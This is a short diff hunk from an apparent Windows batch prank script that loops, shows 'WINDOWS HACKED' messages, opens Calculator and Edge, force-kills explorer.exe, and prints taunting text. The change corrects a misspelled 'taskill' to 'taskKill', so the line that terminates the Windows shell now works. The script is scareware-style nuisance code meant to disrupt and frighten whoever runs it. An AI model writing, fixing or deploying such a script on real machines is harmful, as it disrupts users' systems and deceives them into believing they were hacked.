@@ -9,6 +9,6 @@ msg "WINDOWS HACKED"
 msg "hahahahaha"
 start calc
 start edge
-taskill /f /im explorer.exe
+taskKill /f /im explorer.exe
 echo HAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAHAHAHAHAHAHA YOU PC HACKED
 goto loop
